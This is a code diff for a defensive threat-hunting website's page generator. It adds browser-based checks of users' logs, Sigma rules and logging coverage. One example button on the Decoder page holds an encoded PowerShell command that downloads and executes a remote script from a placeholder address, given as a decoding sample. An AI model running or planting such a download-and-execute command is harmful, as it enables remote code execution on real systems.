@@ -1,7 +1,9 @@
 import { plainTypography } from '../editorial/style.ts'
 import { longDate, plural } from '../editorial/words.ts'
 import { eventsFor, programOf } from '../engine/events.ts'
-import type { Level, Outcome, Rule } from '../engine/types.ts'
+import { nextRules } from '../checks/rules.ts'
+import { isAlerting } from '../engine/verdict.ts'
+import type { Category, Level, Outcome, Rule } from '../engine/types.ts'
 import type { StoredBrief } from '../pipeline/briefs.ts'
 import type { Attack, Hunt, Knowledge, ProgramNote } from '../pipeline/knowledge.ts'
 import { isTracked, type Behaviour, type Stats } from '../pipeline/ledger.ts'
@@ -66,6 +68,12 @@ function briefCards(briefs: StoredBrief[]): string {
   return `<ul class="rows">${briefs.map(brief => `<li><a href="{root}briefs/${brief.slug}/"><strong>${escape(brief.title)}</strong><span>${escape(brief.description)}</span></a><time class="meta" datetime="${brief.date}">${longDate(brief.date)}</time></li>`).join('')}</ul>`
 }
 
+/** The four questions, on every page that answers one. */
+const modes = (current: string): string => `<nav class="modes" aria-label="What to check">${([
+  ['check/', 'check', 'A command', 'Would a rule catch it?'], ['logs/', 'logs', 'My logs', 'Is something bad in here?'],
+  ['my-rules/', 'own', 'My rules', 'What do they miss?'], ['logging/', 'logging', 'My logging', 'What can I even see?'],
+] as [string, Icon, string, string][]).map(([href, name, title, text]) => `<a href="{root}${href}"${href === current ? ' aria-current="page"' : ''}>${icon(name)}<span><strong>${title}</strong><small>${text}</small></span></a>`).join('')}</nav>`
+
 const checker = (rows: number, value: string): string => `<div class="checker">
 <label class="visually-hidden" for="input">Commands to check</label>
 <textarea id="input" rows="${rows}" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Paste a command, or a whole threat report">${escape(value)}</textarea>
@@ -93,6 +101,9 @@ function home(data: SiteData): Page {
     ['depends', stats.outcomes.depends, 'depend on missing details'], ['silent', stats.outcomes.silent, 'match nothing at all'],
   ]
   const cards: [string, Icon, string, string][] = [
+    ['logs/', 'logs', 'Search my logs for attacks', 'Open a CSV or JSON export. Nothing is uploaded and nothing needs installing.'],
+    ['my-rules/', 'own', 'See what my rules miss', 'Test your own Sigma rules, or see which public ones to switch on first.'],
+    ['logging/', 'logging', 'Find my blind spots', 'Tick the logs you collect and see which attacks stay invisible.'],
     ['hunts/', 'hunts', 'Start a hunt', `${Object.keys(hunts).length} step-by-step hunts, each with real commands to search for.`],
     ['rules/', 'rules', 'Find a detection rule', `Search ${number(rules.length)} public rules and copy the KQL for Microsoft Defender.`],
     ['behaviors/', 'library', 'Browse real attacks', `${number(stats.behaviours)} commands that attackers ran, taken from ${stats.reports} reports.`],
@@ -104,7 +115,8 @@ function home(data: SiteData): Page {
     path: '', title: 'HuntDeck', script: 'check.js',
     description: `Paste a command from a threat report and see which of ${number(rules.length)} public detection rules would catch it, which would miss it, and how to hunt for it.`,
     body: `<section class="hero"><h1>Would anyone notice this attack?</h1>
-<p class="lede">Paste a command an attacker used. HuntDeck tells you whether any of ${number(rules.length)} public detection rules would catch it, and how to hunt for it if none would.</p>
+<p class="lede">Paste a command an attacker used and see whether any of ${number(rules.length)} public detection rules would catch it. Then try your own logs and rules. Free, no account, and nothing leaves your browser.</p>
+${modes('check/')}
 ${checker(4, sample ? sample.b.artifact.raw : EXAMPLES[1]![1])}</section>
 <section id="output" aria-live="polite">${sample ? resultCard(sample.b.artifact, sample.b.verdict, { commit, note: knowledge.program(sample.b.artifact), telemetry: knowledge.telemetry(sample.b.artifact), href: `{root}behaviors/${sample.b.id}/`, id: sample.b.id }) : ''}</section>
 
@@ -152,7 +164,7 @@ function behaviourPage(b: Behaviour, data: SiteData): Page {
   const techniques = techniquesOf(b)
   const since = data.since(b)
   const names = { elastic: 'Elastic', splunk: 'Splunk', hearth: 'HEARTH', microsoft: 'Microsoft KQL' }
-  const label = programs.at(-1)?.replace(/\.exe$/, '') ?? { registry: 'Registry change', pipe: 'Named pipe', script: 'PowerShell', file: 'File', command: 'Command' }[artifact.kind]
+  const label = programs.at(-1)?.replace(/\.exe$/, '') ?? { registry: 'Registry key', pipe: 'Named pipe', script: 'PowerShell', file: 'File', command: 'Command' }[artifact.kind]
   const title = `${LABEL[verdict.outcome]}: ${short(artifact.raw, 64)}`
   const facts: [string, string][] = [
     ['First reported', longDate(b.firstReported)],
@@ -313,6 +325,77 @@ const select = (name: string, label: string, options: [string, string][]): strin
   `<label><span class="visually-hidden">${label}</span><select name="${name}" aria-label="${label}"><option value="">${label}</option>${options.map(([value, text]) => `<option value="${value}">${text}</option>`).join('')}</select></label>`
 const PLATFORMS: [string, string][] = [['windows', 'Windows'], ['linux', 'Linux'], ['macos', 'macOS']]
 
+const LOGS: [Category, string, string][] = [
+  ['process_creation', 'Command lines', 'Every program that starts, with its full command. The most useful log for hunting.'],
+  ['ps_script', 'PowerShell scripts', 'The text of scripts, including those that were encoded or never saved to disk.'],
+  ['registry', 'Registry changes', 'Writes to the Windows settings database, where attackers switch off tools and stay after a reboot.'],
+  ['pipe_created', 'Named pipes', 'A Windows channel between programs. Attack frameworks often leave a recognizable name.'],
+]
+const LOG_NOTES: Record<string, string> = { process_creation: 'command.windows', ps_script: 'script.windows', registry: 'registry.windows', pipe_created: 'pipe.windows' }
+
+/** How many attacks each combination of logs shows, and how many a rule would catch in it. */
+export function loggingData({ tracked, rules }: SiteData): { total: number; order: string[]; groups: [number, number, number][] } {
+  const order = LOGS.map(([category]) => category as string)
+  const category = new Map(rules.map(rule => [rule.id, rule.category]))
+  const bit = (name: string | undefined): number => { const i = order.indexOf(name ?? ''); return i < 0 ? 0 : 1 << i }
+  const groups = new Map<string, number>()
+  for (const b of tracked) {
+    const visible = eventsFor(b.artifact).reduce((mask, event) => mask | bit(event.category), 0)
+    const caught = b.verdict.hits.filter(isAlerting).reduce((mask, rule) => mask | bit(category.get(rule.id)), 0)
+    groups.set(`${visible},${caught}`, (groups.get(`${visible},${caught}`) ?? 0) + 1)
+  }
+  return { total: tracked.length, order, groups: [...groups].map(([key, n]) => { const [visible, caught] = key.split(',').map(Number); return [visible!, caught!, n] }) }
+}
+
+function ownPages(data: SiteData): Page[] {
+  const { stats, tracked, rules, commit, knowledge } = data
+  const library = new Map(rules.map(rule => [rule.id, rule]))
+  const start = nextRules(tracked.map(b => ({ id: b.id, artifact: b.artifact, outcome: b.verdict.outcome, rules: b.verdict.hits.map(rule => rule.id) })), new Set(), new Set(rules.filter(isAlerting).map(rule => rule.id)), 25)
+  const covers = start.reduce((n, item) => n + item.adds, 0)
+  const logging = loggingData(data)
+  return [
+    {
+      path: 'logs/', title: 'Check my logs', script: 'logs.js',
+      description: 'Open an exported log and see which commands match public detection rules or real attacks. It runs in your browser and uploads nothing.',
+      body: `${heading('Check my logs', 'Open an exported log. HuntDeck tests every command in it against public detection rules and against commands from real attacks, then shows what to look at first.')}
+${modes('logs/')}
+<div class="checker"><label class="visually-hidden" for="input">Log lines</label><textarea id="input" rows="6" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Drop a CSV or JSON file here, or paste log lines"></textarea>
+<div class="checker-bar"><label class="primary file">Open a file<input type="file" id="file" accept=".csv,.tsv,.json,.jsonl,.ndjson,.txt,.log,.evtx"></label><button id="run" type="button" class="ghost">Check pasted text</button><button id="sample" type="button" class="ghost">Try a sample log</button>${select('platform', 'Detect system', PLATFORMS).replace('<select ', '<select id="platform" ')}</div></div>
+<p class="meta private" id="status" role="status">The log stays on your computer. HuntDeck has no server to send it to.</p>
+<section id="output" aria-live="polite"></section>
+<section><h2>How to get a log file</h2><p>Any table with a column of command lines works. Column names from these sources are recognized.</p>
+<dl class="advice card"><dt>Microsoft Defender XDR</dt><dd>In advanced hunting, open the <code>DeviceProcessEvents</code> table for the days you want and choose Export.</dd>
+<dt>Sysmon or Security 4688</dt><dd>Export from your SIEM as CSV or JSON. Event 4688 needs the command line setting switched on.</dd>
+<dt>Splunk, Elastic, others</dt><dd>Export process events as CSV or JSON. Include the command, the program, the parent program, the computer, the user and the time.</dd>
+<dt>One Windows computer</dt><dd>Run this in PowerShell as administrator, then open the file it writes. It reads Sysmon events. Sysmon must be installed.<pre><code>Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-Sysmon/Operational'; Id=1} -MaxEvents 20000 | Select-Object TimeCreated,MachineName,Message | Export-Csv sysmon.csv -NoTypeInformation</code></pre></dd></dl>
+<p>No match does not mean the log is clean. It means that no public rule and no reported command matched.</p></section><noscript><p>This page needs JavaScript.</p></noscript>`,
+    },
+    {
+      path: 'my-rules/', title: 'Check my rules', script: 'ownrules.js',
+      description: `Test your own Sigma rules against ${stats.behaviours} commands from real attacks, and see which public rules to switch on first.`,
+      body: `${heading('Check my rules', `Open your Sigma rules. HuntDeck tests them against ${number(stats.behaviours)} commands from real attacks, then shows what they catch, what they miss and which rules to add.`)}
+${modes('my-rules/')}
+<div class="checker"><label class="visually-hidden" for="input">Sigma rules</label><textarea id="input" rows="7" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Drop Sigma files here, paste a rule, or paste the IDs of public Sigma rules you use"></textarea>
+<div class="checker-bar"><button id="run" type="button" class="primary">Check</button><label class="ghost file">Open files<input type="file" id="file" multiple accept=".yml,.yaml,.txt,.csv,.json"></label><label class="ghost file">Open a folder<input type="file" id="folder" webkitdirectory></label></div></div>
+<p class="meta private" id="status" role="status">Your rules stay on your computer. HuntDeck has no server to send them to.</p>
+<div class="examples"><span class="meta">Try it:</span><button type="button" class="chip" data-example="${start.slice(0, 5).map(item => item.id).join('\n')}">Five public rules, by ID</button></div>
+<section id="output" aria-live="polite"></section>
+<section><h2>No rules yet? Switch on these 25 first</h2>
+<p>These ${start.length} public rules catch ${number(covers)} of the ${number(stats.outcomes.fires)} attacker commands that any public rule would alert on. They are in order: each one adds the most to those above it. The order reflects the reports collected here, and some rules will need tuning on your network.</p>
+<ol class="rules boxed">${start.map(({ id, adds }) => ruleRow(library.get(id)!, commit, `Adds ${adds} ${plural(adds, 'command')}.`)).join('')}</ol></section><noscript><p>Testing your own rules needs JavaScript.</p></noscript>`,
+    },
+    {
+      path: 'logging/', title: 'Check my logging', script: 'logging.js',
+      description: 'Tick the logs you collect and see how many real attacker commands you would be able to see.',
+      body: `${heading('Check my logging', 'A rule cannot catch what was never recorded. Tick the logs you collect to see how much of a real attack you would be able to see.')}
+${modes('logging/')}
+<div class="stats" data-logging="${escape(JSON.stringify(logging))}" aria-live="polite"><div class="stat"><b id="seen">${number(logging.groups.reduce((n, [visible, , size]) => n + (visible & 1 ? size : 0), 0))}</b><span>of ${number(stats.behaviours)} attacker commands visible in your logs</span></div><div class="stat"><b id="caught">${number(logging.groups.reduce((n, [, caught, size]) => n + (caught & 1 ? size : 0), 0))}</b><span>would raise an alert, with every public rule switched on</span></div><div class="stat"><b id="blind">${number(logging.groups.reduce((n, [visible, , size]) => n + (visible & 1 ? 0 : size), 0))}</b><span>leave no trace you could search</span></div></div>
+${LOGS.map(([category, title, text], i) => { const note = knowledge.all.telemetry[LOG_NOTES[category]!]!; return `<div class="card log"><label class="switch"><input type="checkbox" data-log="${category}"${i ? '' : ' checked'}><strong>${title}</strong></label><p>${text}</p><p class="meta" data-adds></p><details><summary>How to collect it</summary><ul>${note.sources.map(source => `<li>${escape(source)}</li>`).join('')}</ul><p>${escape(note.gap)}</p></details></div>` }).join('')}
+<p class="meta">The count covers what reports quote, which is mostly command lines. Registry keys count as visible when they are written, because these logs do not show reads. Network, cloud and sign-in logs matter as well, and HuntDeck does not measure them. Your ticks are saved in this browser.</p><noscript><p>Changing the boxes needs JavaScript.</p></noscript>`,
+    },
+  ]
+}
+
 function toolPages(data: SiteData): Page[] {
   const { stats, tracked, rules, reports } = data
   return [
@@ -320,9 +403,11 @@ function toolPages(data: SiteData): Page[] {
       path: 'check/', title: 'Check a command', script: 'check.js',
       description: 'Test commands or a whole threat report against public detection rules, in your browser.',
       body: `${heading('Check a command', 'Paste one command, a list, or the full text of a threat report. HuntDeck finds the commands and tests each one.')}
+${modes('check/')}
 ${checker(8, '')}<section id="output" aria-live="polite"><div class="empty">${icon('check')}<p>Results appear here.</p></div></section>
 <noscript><p>This page needs JavaScript. The same engine runs from the command line.</p></noscript>`,
     },
+    ...ownPages(data),
     {
       path: 'behaviors/', title: 'Attack library', script: 'library.js', wide: true,
       description: 'Commands from real attacks, each tested against public detection rules.',
@@ -347,9 +432,9 @@ ${checker(8, '')}<section id="output" aria-live="polite"><div class="empty">${ic
 <noscript><p>This page needs JavaScript.</p></noscript>`,
     },
     {
-      path: 'toolbox/', title: 'Toolbox', script: 'toolbox.js',
+      path: 'toolbox/', title: 'Decoder', script: 'toolbox.js',
       description: 'Decode commands, extract and defang indicators, and convert timestamps in your browser.',
-      body: `${heading('Toolbox', 'Paste anything suspicious. HuntDeck decodes it, pulls out the indicators and converts timestamps. It all happens in your browser.')}
+      body: `${heading('Decoder', 'Paste anything suspicious. HuntDeck decodes it, pulls out the indicators and converts timestamps. It all happens in your browser.')}
 <div class="checker"><label class="visually-hidden" for="input">Text</label><textarea id="input" rows="7" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="An encoded command, a log line, a list of addresses or a timestamp"></textarea></div>
 <div class="examples"><span class="meta">Try one:</span><button type="button" class="chip" data-example="powershell.exe -nop -w hidden -enc ${Buffer.from("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a.ps1')", 'utf16le').toString('base64')}">Encoded PowerShell</button><button type="button" class="chip" data-example="The implant calls hxxps://cdn[.]example[.]net/u.php and 203.0.113.7, then drops 3f2b8f0c1d4e5a6978b0c1d2e3f40516 (CVE-2025-54309).">Text from a report</button><button type="button" class="chip" data-example="134108352000000000">Windows timestamp</button></div>
 <div id="output"><div class="empty">${icon('toolbox')}<p>Results appear here.</p></div></div><noscript><p>This page needs JavaScript.</p></noscript>`,
@@ -380,6 +465,7 @@ export function allPages(data: SiteData, texts: Record<string, string>): Page[] 
     ...reports.map(report => reportPage(report, data)),
     { path: 'guide/', title: 'Guide', description: 'What HuntDeck does and how to use it, in plain words.', body: article(texts.guide!) },
     { path: 'method/', title: 'How it works', description: 'How HuntDeck turns a threat report into results against public Sigma rules.', body: article(texts.method!) },
+    { path: 'compare/', title: 'How it compares', description: 'When to use HuntDeck, and when another tool is the better choice.', body: article(texts.compare!) },
     { path: 'about/', title: 'About', description: 'What HuntDeck is, what it is not, and who it depends on.', body: article(texts.about!) },
     { path: '404.html', title: 'Not found', description: 'This page does not exist.', body: '<h1>Page not found</h1><p class="lede">This address does not exist. <a href="{root}">Go to the home page</a>.</p>' },
   ]
